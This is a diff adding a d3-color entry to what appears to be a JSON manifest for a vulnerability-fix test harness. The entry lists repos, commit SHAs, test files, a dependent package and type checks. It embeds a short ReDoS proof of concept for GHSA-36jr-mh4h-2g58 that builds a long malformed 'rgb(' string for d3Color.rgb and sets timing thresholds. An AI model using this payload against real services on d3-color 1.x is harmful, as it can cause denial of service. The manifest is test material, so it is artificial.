@@ -475,6 +475,82 @@
         "version": "5.7.1"
       },
       "na": {}
+    },
+    {
+      "id": "d3-color",
+      "example": "d3-color-resurrected",
+      "legacy": {
+        "name": "d3-color",
+        "version": "1.4.1"
+      },
+      "control": {
+        "version": "3.1.0",
+        "why": "upstream release that fixes GHSA-36jr-mh4h-2g58 (the only fixed release; 1.x and 2.x got no fix). It is also ESM only (type: module, exports default ./src/index.js, no CommonJS build), so on Node 22.11 every require('d3-color') fails with ERR_REQUIRE_ESM (census row N2); from Node 22.12 require(esm) is on by default and it loads"
+      },
+      "w1": {
+        "repo": "https://github.com/d3/d3-color.git",
+        "tag": "v1.4.1",
+        "sha": "e87dc62c4bd4641534e81d8b0a42e472ab88156d",
+        "entry": ["dist/d3-color.js"],
+        "deps": ["tape@4.11.0"],
+        "run": {
+          "kind": "tape",
+          "files": [
+            "test/color-test.js",
+            "test/cubehelix-test.js",
+            "test/gray-test.js",
+            "test/hcl-test.js",
+            "test/hsl-test.js",
+            "test/lab-test.js",
+            "test/lch-test.js",
+            "test/rgb-test.js"
+          ]
+        },
+        "deviation": "upstream `npm test` is `rollup -c` (pretest) then `tape 'test/**/*-test.js' && eslint src test`. The tests require('../'), whose main is dist/d3-color.js, which the tag does not commit; the entry file is written there pointing at the subject instead of building it with rollup. Each of the eight *-test.js files is run with node and its TAP parsed (tape 4.11.0, the version in the tag's yarn.lock); eslint is not part of the verdict. src/*.js at the tag are byte-identical to the 1.4.1 tarball."
+      },
+      "w2": [],
+      "w3": [
+        {
+          "name": "d3-hcg",
+          "version": "0.0.7",
+          "repo": "https://github.com/d3/d3-hcg.git",
+          "tag": "v0.0.7",
+          "sha": "e302a7c3954797588d1ac7c9526f9a56c8c2fb06",
+          "why": "d3-hcg 0.0.7 depends on d3-color 1 and builds its HCG colour space on d3-color's color.prototype and rgb; its tape suite is census row N2 (79 tests)",
+          "prepare": [["npm", "run", "pretest"]],
+          "run": {
+            "kind": "tape",
+            "files": ["test/hcg-test.js"]
+          },
+          "deviation": "upstream `npm test` is a pretest that builds build/d3-hcg.js with rollup 0.34 (d3-color external), then `tape 'test/**/*-test.js' && eslint index.js src test`. Here the pretest runs as is, test/hcg-test.js (the only *-test.js) is run with node and its TAP parsed, and eslint is not part of the verdict."
+        }
+      ],
+      "w5": {
+        "pocs": [
+          {
+            "advisory": "GHSA-36jr-mh4h-2g58",
+            "source": "https://security.snyk.io/vuln/SNYK-JS-D3COLOR-1076592 (PoC by Yeting Li, referenced by the GHSA; the GHSA text has none). Its `var d3Color = require(\"d3-color\")` line is replaced by the binding. The loop over i = 1..5,000,000 (one attack every 1000) is cut to its i = 50000 iteration (50,005 characters), which took 1.65 s on legacy 1.4.1 and 2 ms on 3.1.0 (Node 22.11, Apple silicon); the full loop cannot finish on legacy.",
+            "kind": "redos",
+            "binding": "d3Color",
+            "code": "// d3Color.rgb(\"rgb(255,255,255)\")\n\nfunction build_blank(n) {\n    var ret = \"rgb(\"\n    for (var i = 0; i < n; i++) {\n        ret += \"1\"\n    }\n    return ret + \"!\";\n}\n\nvar i = 50000;\nvar time = Date.now();\nvar attack_str = build_blank(i)\nd3Color.rgb(attack_str)\nvar time_cost = Date.now() - time;\nconsole.log(\"attack_str.length: \" + attack_str.length + \": \" + time_cost+\" ms\")",
+            "exploitMs": 500,
+            "safeMs": 50
+          }
+        ]
+      },
+      "w6": {
+        "sha": "451dc8fc19383bc12af59522020e571957f1684e",
+        "dir": "types/d3-color/v1",
+        "testFile": "d3-color-tests.ts",
+        "module": "d3-color",
+        "typescript": "5.6.3",
+        "lib": ["es6", "dom"],
+        "deviation": "compiled with lib es6 and dom, as types/d3-color/v1/tsconfig.json at this commit does (the test file calls console.log, which lib es6 alone does not declare)"
+      },
+      "na": {
+        "W2": "fix commit 994d8fd (PR #100, released in 3.1.0) changed only src/color.js and added no test",
+        "W4": "no committed real-world corpus in round 5"
+      }
     }
   ]
 }
